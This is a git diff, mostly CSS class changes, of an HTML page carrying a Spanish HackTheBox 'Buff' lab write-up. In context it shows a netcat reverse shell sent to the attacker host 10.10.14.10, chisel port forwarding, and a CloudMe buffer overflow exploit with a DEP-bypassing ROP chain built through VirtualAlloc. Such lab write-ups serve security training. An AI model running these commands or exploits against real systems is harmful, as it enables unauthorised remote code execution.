@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -183,7 +182,7 @@ buff\shaun
 </code></pre></div></div><br>
 
 <p class="plain-text">Para conseguir una shell algo mas interactiva podemos descargar y ejecutar <code class="language-plaintext highlighter-rouge">netcat</code> para enviarnos una <code class="language-plaintext highlighter-rouge">powershell</code>, ya con la shell podemos leer la primer <code class="language-plaintext highlighter-rouge">flag</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ve">C:\xampp\htdocs\gym\upload> </span><span class="p">curl 10.10.14.10/netcat.exe -o C:\ProgramData\netcat.exe  
 
 </span><span class="ve">C:\xampp\htdocs\gym\upload> </span><span class="p">C:\ProgramData\netcat.exe -e powershell 10.10.14.10 443  </span>
@@ -209,7 +208,7 @@ PS C:\xampp\htdocs\gym\upload></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Algo interesante es que en la carpeta de descargas del usuario shaun podemos ver el instalador de <code class="language-plaintext highlighter-rouge">CloudMe</code> de versión <code class="language-plaintext highlighter-rouge">1.11.2</code> que parece ser bastante antigua</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\shaun\Downloads> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Users\shaun\Downloads
@@ -222,7 +221,7 @@ PS C:\Users\shaun\Downloads></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Mirando los procesos actuales podemos ver que el programa <code class="language-plaintext highlighter-rouge">CloudMe</code> esta corriendo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\shaun\Downloads> </span><span class="am">Get-Process </span><span class="p">| </span><span class="am">Select-Object </span><span class="c1">-First </span><span class="p">5
 
 Handles  NPM(K)    PM(K)      WS(K)     CPU(s)     Id  SI ProcessName
@@ -237,7 +236,7 @@ PS C:\Users\shaun\Downloads></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo el puerto <code class="language-plaintext highlighter-rouge">8888</code> del programa solo se expone en local por lo que tendremos que usar <code class="language-plaintext highlighter-rouge">chisel</code> para transferir ese puerto a nuestro host y tener conexion</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">curl </span><span class="p">10.10.14.10/chisel.exe </span><span class="c1">-o </span><span class="p">chisel.exe
 PS C:\ProgramData> </span><span class="am">.\chisel.exe </span><span class="p">client 10.10.14.10:9999 R:8888:127.0.0.1:8888  
 client: Connecting to ws://10.10.14.10:9999
@@ -253,7 +252,7 @@ client: Connected (Latency 12.395ms)</span>
 <a href="/hackthebox/buff/3.png" target="_blank"><div><p><img src="/hackthebox/buff/3.png"></p></div></a>
 
 <p class="plain-text">La primera parte será corromper el programa, asi que enviaremos una cantidad excesiva de <code class="language-plaintext highlighter-rouge">1500 A's</code> esperando que se sobrescriba la dirección de retorno</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote
 
@@ -270,7 +269,7 @@ shell.sendline(payload)</span>
 [</span><span class="az">*</span><span class="p">] Closed connection to 127.0.0.1 port 8888</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (23ac.3af0): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -282,7 +281,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00210202
 </code></pre></div></div><br>
 
 <p class="plain-text">Sabemos que el programa en algun punto sobrescribe algun puntero y corrompe, ahora necesitamos saber cuantos bytes son necesarios antes de sobrescribir ese puntero que toma como valor <code class="language-plaintext highlighter-rouge">eip</code> para ello usaremos <code class="language-plaintext highlighter-rouge">pattern_create</code> para crear un patrón especialmente diseñado para encontrar el offset a ese puntero</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona pattern_create 1500
 Hold on...
 [+] Command used:
@@ -296,7 +295,7 @@ It's better to open C:\mona\pattern.txt and copy the pattern from the file</span
 </code></pre></div></div><br>
 
 <p class="plain-text">Modificamos el script cambiando las <code class="language-plaintext highlighter-rouge">A's</code> por la cadena especialmente diseñada para encontrar un <code class="language-plaintext highlighter-rouge">offset</code>, corremos de nuevo el programa y nuevamente se corrompe</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote
 
@@ -307,7 +306,7 @@ shell.sendline(payload)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Lo que haremos sera usar <code class="language-plaintext highlighter-rouge">pattern_offset</code> para encontrar el offset o bytes basura necesarios antes de sobrescribir el puntero al que apunta <code class="language-plaintext highlighter-rouge">eip</code> cuando corrompe, como argumento simplemente le pasamos el registro y encuentra un offset de <code class="language-plaintext highlighter-rouge">1052</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (ce4.116c): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -332,7 +331,7 @@ Looking for 1jB0 in pattern of 500000 bytes
 </code></pre></div></div><br>
 
 <p class="plain-text">Para comprobarlo enviaremos <code class="language-plaintext highlighter-rouge">A's</code> hasta antes de sobreescribirlo, en ese registro enviaremos 4 <code class="language-plaintext highlighter-rouge">B's</code> y simulando un shellcode dejaremos <code class="language-plaintext highlighter-rouge">C's</code> en el stack</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote
 
@@ -349,7 +348,7 @@ shell.sendline(payload)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al enviar el exploit podemos ver que <code class="language-plaintext highlighter-rouge">eip</code> vale <code class="language-plaintext highlighter-rouge">0x42424242</code> que son las <code class="language-plaintext highlighter-rouge">B's</code> y justo en el stack estan las <code class="language-plaintext highlighter-rouge">C's</code>, la idea sera saltar al <code class="language-plaintext highlighter-rouge">esp</code> para interpretar las instrucciones</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">g
 (3698.23c): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -371,7 +370,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00210202
 </code></pre></div></div><br>
 
 <p class="plain-text">Lo siguiente sera detectar <code class="language-plaintext highlighter-rouge">badchars</code> por lo que con <code class="language-plaintext highlighter-rouge">mona</code> crearemos una lista con todos los caracteres posibles, esto nos creara un archivo <code class="language-plaintext highlighter-rouge">txt</code> y un <code class="language-plaintext highlighter-rouge">bin</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona bytearray
 Hold on...
 [+] Command used:
@@ -394,7 +393,7 @@ Binary output saved in C:\mona\bytearray.bin</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Modificaremos el script para que los bytes se guarden en el stack al corromper</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote
 
@@ -421,7 +420,7 @@ shell.sendline(payload)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Enviamos y al ejecutar la comparación podemos ver <code class="language-plaintext highlighter-rouge">unmodified</code> quiere decir que todos los caracteres enviados se procesaron correctamente en el programa, esto es una buena noticia ya que no tendremos restricciones a la hora de crear el exploit</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">g
 (2ec0.3e6c): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -451,7 +450,7 @@ Comparing bytes from file with memory :
 </code></pre></div></div><br>
 
 <p class="plain-text">Listando los modulos con <code class="language-plaintext highlighter-rouge">mona</code> encontramos la libreria <code class="language-plaintext highlighter-rouge">qt5core.dll</code> sin nunguna proteccion, podemos buscar en el un <code class="language-plaintext highlighter-rouge">gadget</code> para saltar y ejecutar el stack</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona modules -cm os=false
 Hold on...
 [+] Command used:
@@ -488,7 +487,7 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">Para saltar a la pila donde se guarda el shellcode y se interprete necesitamos una dirección con un gadget que salte al <code class="language-plaintext highlighter-rouge">esp</code>, con <code class="language-plaintext highlighter-rouge">mona</code> encontramos varias instrucciones, la que mas se repite es <code class="language-plaintext highlighter-rouge">call esp</code> que podemos usar sin problemas</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona jmp -r esp -m qt5core.dll
 Hold on...
 [+] Command used:
@@ -565,7 +564,7 @@ shellcode += b"\x63\x2e\x65\x78\x65\x00"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El exploit final enviara basura hasta entes del <code class="language-plaintext highlighter-rouge">eip</code>, en el escribira una direccion que ejecuta un <code class="language-plaintext highlighter-rouge">call esp</code> y como ahi estará nuestro shellcode lo interpretara</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, p32
 
@@ -677,7 +676,7 @@ C:\Windows\system32></span>
 <a href="/hackthebox/buff/5.png" target="_blank"><div><p><img src="/hackthebox/buff/5.png"></p></div></a>
 
 <p class="plain-text">Al correr el exploit con <code class="language-plaintext highlighter-rouge">DEP</code> activado podemos ver que corrompe justo al inicio del shellcode, esto es porque no se le permite ejecutarlo ya que la proteccion del stack es <code class="language-plaintext highlighter-rouge">PAGE_READWRITE</code> impidiendo la ejecución de instrucciones en el</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (c94.2974): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -698,7 +697,7 @@ Type:              00020000  MEM_PRIVATE</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Hay varias funciones que nos permiten cambiar este privilegio entre ellas <code class="language-plaintext highlighter-rouge">VirtualProtect</code>, <code class="language-plaintext highlighter-rouge">WriteProcessMemory</code> o la que usaremos <code class="language-plaintext highlighter-rouge">VirtualAlloc</code> ya que al reservar memoria se le permite indicar la proteccion de esta por lo que si reservamos una página del stack conseguimos cambiar sus protecciones a algo con <code class="language-plaintext highlighter-rouge">EXECUTE</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">LPVOID </span><span class="na">VirtualAlloc</span><span class="p">(
   [</span><span class="mi">in</span><span class="p">,</span><span class="mi"> optional</span><span class="p">]</span><span class="no"> LPVOID</span><span class="p"> lpAddress,
   [</span><span class="mi">in</span><span class="p">]           </span><span class="no">SIZE_T</span><span class="p"> dwSize,
@@ -708,7 +707,7 @@ Type:              00020000  MEM_PRIVATE</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Veamos que debemos pasar como argumentos, <code class="language-plaintext highlighter-rouge">lpAddress</code> será la dirección donde se revervara memoria, en este caso será el stack o <code class="language-plaintext highlighter-rouge">esp</code>, luego tenemos <code class="language-plaintext highlighter-rouge">dwSize</code> en este caso solo reservaremos el tamaño de una página, luego viene <code class="language-plaintext highlighter-rouge">flAllocationType</code> la <a href="https://learn.microsoft.com/es-es/windows/win32/api/memoryapi/nf-memoryapi-virtualalloc#parameters">documentación</a> nos dice que si indicamos una dirección debemos usar <code class="language-plaintext highlighter-rouge">MEM_COMMIT</code> o <code class="language-plaintext highlighter-rouge">0x1000</code>, finalmente <code class="language-plaintext highlighter-rouge">flProtect</code> donde usaremos <code class="language-plaintext highlighter-rouge">PAGE_EXECUTE_READWRITE</code> o <code class="language-plaintext highlighter-rouge">0x40</code> para hacer el stack ejecutable y asi ejecutar el shellcode de forma correcta</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang=""><div class="highlight"><pre class="highlight">
 <code><span class="p">lpAddress        = &esp
 dwSize           = 0x1
 flAllocationType = 0x1000  
@@ -716,7 +715,7 @@ flProtect        = 0x40</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Algo a tener en cuenta es que los argumentos se pasan en el stack, como tenemos <code class="language-plaintext highlighter-rouge">DEP</code> habilitado hay pocos gadgets que ejecuten un <code class="language-plaintext highlighter-rouge">push</code> de un solo registro sin intentar ejecutar algo más, un método es utilizar el gadget <code class="language-plaintext highlighter-rouge">pushad; ret;</code> que ejecuta un <code class="language-plaintext highlighter-rouge">push</code> de todos los registros en un orden especifico que es el siguiente</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang=""><div class="highlight"><pre class="highlight">
 <code><span class="p">Temp := (ESP);
 Push(EAX);
 Push(ECX);
@@ -729,7 +728,7 @@ Push(EDI);</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El ultimo argumento <code class="language-plaintext highlighter-rouge">lpAddress</code> indica el inicio de donde reservaremos memoria asi que tenemos que adaptarnos al orden de <code class="language-plaintext highlighter-rouge">pushad</code>, tendremos que guardar los valores de los otros <code class="language-plaintext highlighter-rouge">3</code> argumentos en orden inverso a partir del <code class="language-plaintext highlighter-rouge">push</code> de <code class="language-plaintext highlighter-rouge">Temp</code> o <code class="language-plaintext highlighter-rouge">esp</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang=""><div class="highlight"><pre class="highlight">
 <code><span class="p">$ecx = flProtect
 $edx = flAllocationType
 $ebx = dwSize
@@ -746,7 +745,7 @@ $esp = lpAddress</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Guardamos los valores de los argumentos en los registros que definimos antes, para ello podemos usar gadgets <code class="language-plaintext highlighter-rouge">pop ???; ret;</code> y como <code class="language-plaintext highlighter-rouge">0x00</code> no es un badchar nos permite enviar los valores directamente a diferencia de si lo fuera</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">rop</span><span class="o"> +=</span><span class="p"> p32(</span><span class="mi">0x68ae4fe3</span><span class="p">)</span><span class="c1"> # pop ecx; ret;</span><span class="p">
 rop </span><span class="o">+= </span><span class="p">p32(</span><span class="mi">0x40</span><span class="p">)</span><span class="c1">       # flProtect</span><span class="p">
 rop </span><span class="o">+= </span><span class="p">p32(</span><span class="mi">0x68ae2632</span><span class="p">)</span><span class="c1"> # pop edx; ret;</span><span class="p">
@@ -756,7 +755,7 @@ rop </span><span class="o">+= </span><span class="p">p32(</span><span class="mi"
 </code></pre></div></div><br>
 
 <p class="plain-text">Como nos queda un registro al inicio de <code class="language-plaintext highlighter-rouge">pushad</code> y no afectará al resto guardaremos la función <code class="language-plaintext highlighter-rouge">VirtualAlloc</code> en <code class="language-plaintext highlighter-rouge">eax</code> para poder saltar a el, antes obtendremos su <code class="language-plaintext highlighter-rouge">IAT</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona getiat -m qt5core.dll -s virtualalloc
 Hold on...
 [+] Command used:
@@ -778,13 +777,13 @@ Hold on...
 1 entries found</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">rop</span><span class="o"> +=</span><span class="p"> p32(</span><span class="mi">0x68ae7ee3</span><span class="p">)</span><span class="c1"> # pop eax; ret;</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p32(</span><span class="mi">0x690398a0</span><span class="p">)</span><span class="c1"> # VirtualAlloc()  </span><span class="p"></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nos quedan 3 registros antes de <code class="language-plaintext highlighter-rouge">Temp</code>, en <code class="language-plaintext highlighter-rouge">edi</code> que sera el primero en ejecutarse simplemente ejecutaremos un <code class="language-plaintext highlighter-rouge">ret</code> y pasaremos al valor de <code class="language-plaintext highlighter-rouge">esi</code> que ejecutará <code class="language-plaintext highlighter-rouge">VirtualAlloc</code>, al terminar la función ejecutará el <code class="language-plaintext highlighter-rouge">pop rbp</code> que limpiara el stack para ejecutar la siguiente instrucción que será el salto al shellcode a ejecutar</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">rop </span><span class="o">+= </span><span class="p">p32(</span><span class="mi">0x68a812c9</span><span class="p">)</span><span class="c1"> # pop ebp; ret;</span><span class="p">
 rop </span><span class="o">+= </span><span class="p">p32(</span><span class="mi">0x68a812c9</span><span class="p">)</span><span class="c1"> # pop ebp; ret;</span><span class="p">
 rop </span><span class="o">+= </span><span class="p">p32(</span><span class="mi">0x68a81b9d</span><span class="p">)</span><span class="c1"> # pop esi; ret;</span><span class="p">
@@ -794,13 +793,13 @@ rop </span><span class="o">+= </span><span class="p">p32(</span><span class="mi"
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya con todos los registros establecidos solo nos queda ejecutar el <code class="language-plaintext highlighter-rouge">pushad; ret;</code>, luego de salir de <code class="language-plaintext highlighter-rouge">VirtualAlloc</code> ejecutaremos un simple <code class="language-plaintext highlighter-rouge">jmp esp</code> para ejecutar el shellcode</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">rop </span><span class="o">+= </span><span class="p">p32(</span><span class="mi">0x68a914f5</span><span class="p">)</span><span class="c1"> # pushad; ret;</span><span class="p">
 rop </span><span class="o">+= </span><span class="p">p32(</span><span class="mi">0x68a98a7b</span><span class="p">)</span><span class="c1"> # jmp esp;</span><span class="p"></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El exploit ejecutará la cadena <code class="language-plaintext highlighter-rouge">rop</code> para modificar los permisos del stack utilizando <code class="language-plaintext highlighter-rouge">VirtualAlloc</code> y una vez este sea ejecutable ejecutará el shellcode</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p32
 
@@ -855,7 +854,7 @@ shell.sendline(payload)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para ver que funcione podemos establecer un breakpoint en <code class="language-plaintext highlighter-rouge">VirtualAlloc</code>, cuando llega ahi podemos comprobar que los parametros esten establecidos correctamente</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp kernel32!VirtualAllocStub
 
 </span><span class="ro">0:000> </span><span class="p">g
@@ -874,7 +873,7 @@ KERNEL32!VirtualAllocStub:
 </code></pre></div></div><br>
 
 <p class="plain-text">Luego de ejecutar la función si volvemos a ver la protección del stack paso de <code class="language-plaintext highlighter-rouge">0x4</code> a <code class="language-plaintext highlighter-rouge">0x40</code> que es igual a <code class="language-plaintext highlighter-rouge">PAGE_EXECUTE_READWRITE</code>, esta protección ya deberia permitirnos ejecutar el shellcode asi que continuamos con la ejecución</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> pt
 eax=00a3a000 ebx=00000001 ecx=6ce90000 edx=00a3a000 esi=68a92e0c edi=68a81011  
 eip=759d2dee esp=00a3aa30 ebp=68a812c9 iopl=0         nv up ei pl zr na pe nc  
